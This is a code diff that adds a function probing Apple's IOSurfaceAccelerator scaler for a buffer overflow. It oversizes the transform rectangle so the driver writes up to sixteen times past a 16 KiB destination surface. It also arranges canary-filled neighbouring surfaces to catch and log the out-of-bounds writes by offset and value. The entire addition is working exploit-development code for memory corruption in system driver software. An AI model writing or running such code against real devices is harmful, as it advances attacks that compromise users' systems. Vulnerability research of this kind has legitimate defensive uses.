@@ -1356,3 +1356,96 @@ int run_scaler_sync(void) {
     CFRelease(acc);
     return winner;
 }
+
+// ---------------------------------------------------------------------------
+// run_scaler_overflow — the rectangle is the write size, so make the rectangle
+// bigger than the destination surface.
+//
+// Everything before this swept parameters that did not control the byte count:
+// the tiled plane size is validated by IOSurfaceCreate (rows > 64 is rejected
+// outright with "dst fail"), and the dst rect was fixed at 32x16. Here the
+// surface stays legal — a plain 64x64 BGRA, 16 KiB — and only the rect grows:
+// (0,0,64,64*K). K=4 asks the driver to write 64 KiB into 16 KiB.
+//
+// Neighbours are plain 256 KiB surfaces, warmed once so their IOVAs exist, then
+// canary-filled. A write that leaves the destination lands in one of them.
+// The source is a gradient (pixel index) so a partial write is readable.
+// ---------------------------------------------------------------------------
+
+int run_scaler_overflow(int phase) {
+    if (!load_iosurface() || !load_accelerator()) return -1;
+
+    IOSurfaceAcceleratorRef acc = NULL;
+    IOReturn kr = gCreate(kCFAllocatorDefault, NULL, &acc);
+    if (kr != kIOReturnSuccess || !acc) {
+        log_both("ovf: accelerator create fail kr=0x%x", kr);
+        return -1;
+    }
+
+    IOSurfaceRef src = make_surface(64, 64, 'BGRA', 64 * 64 * 4, nil, nil);
+    if (!src) { log_both("ovf: src fail"); CFRelease(acc); return -1; }
+
+    // gradient source: word i holds i, so dst tells us which slice landed
+    if (gIOSurfaceLock(src, 0, NULL) == kIOReturnSuccess) {
+        uint32_t *p = (uint32_t *)gIOSurfaceGetBaseAddress(src);
+        if (p) for (size_t i = 0; i < 64 * 64; i++) p[i] = (uint32_t)i;
+        gIOSurfaceUnlock(src, 0, NULL);
+    }
+
+    IOSurfaceRef nb[ALIAS_NEIGHBORS] = { NULL };
+    const int nbs = ALIAS_NEIGHBORS;
+
+    for (int i = 0; i < nbs; i++) {
+        nb[i] = make_surface(ALIAS_DIM, ALIAS_DIM, 'BGRA', ALIAS_BYTES, nil, nil);
+        if (!nb[i]) break;
+        uint32_t warm = 0;
+        uint8_t warm_rect[72];
+        alias_fill_rect(warm_rect, 0, 64, 64, 64, 64);
+        (void)call_transform(acc, src, nb[i], warm_rect, &warm);
+    }
+
+    const int Ks[] = { 1, 2, 3, 4, 6, 8, 12, 16 };
+    int hits = 0;
+
+    for (size_t k = 0; k < sizeof(Ks) / sizeof(Ks[0]); k++) {
+        int K = Ks[k];
+        @autoreleasepool {
+            for (int i = 0; i < nbs; i++)
+                if (nb[i]) fill_surface_pattern(nb[i], ALIAS_NEIGH_PAT + (uint32_t)i, ALIAS_BYTES);
+
+            IOSurfaceRef dst = make_surface(64, 64, 'BGRA', 64 * 64 * 4, nil, nil);
+            if (!dst) { log_both("ovf: dst fail K=%d", K); continue; }
+            fill_surface_pattern(dst, 0xCCCCCCCCu, 64 * 64 * 4);
+
+            uint32_t cmd = 0;
+            uint8_t rect[72];
+            alias_fill_rect(rect, 0, 64, 64, 64, (uint32_t)(64 * K));
+            mark_case("ovf", "plain-bgra", (int64_t)K, 0x4000, 0x100, (uint32_t)(64 * K));
+            IOReturn r = call_transform(acc, src, dst, rect, &cmd);
+
+            log_both("ovf: K=%-2d write=%-6d bytes -> kr=0x%x", K, 64 * 64 * 4 * K, r);
+            dump_words(dst, 4);
+
+            for (int i = 0; i < nbs; i++) {
+                if (!nb[i]) continue;
+                size_t off = 0; uint32_t val = 0;
+                if (alias_first_mismatch(nb[i], ALIAS_NEIGH_PAT + (uint32_t)i,
+                                         ALIAS_BYTES, &off, &val)) {
+                    int changed = scan_surface_pattern(nb[i], ALIAS_NEIGH_PAT + (uint32_t)i,
+                                                       ALIAS_BYTES, &off);
+                    log_both("ovf HIT K=%d nb=%d off=0x%zx val=0x%08x words=%d",
+                             K, i, off, val, changed);
+                    alias_write_hit(phase, (uint32_t)K, 0x100, 0x4000, i, off, val, changed);
+                    hits++;
+                }
+            }
+            CFRelease(dst);
+        }
+    }
+
+    log_both("ovf: done phase=%d hits=%d", phase, hits);
+    for (int i = 0; i < nbs; i++) if (nb[i]) CFRelease(nb[i]);
+    CFRelease(src);
+    CFRelease(acc);
+    return hits;
+}
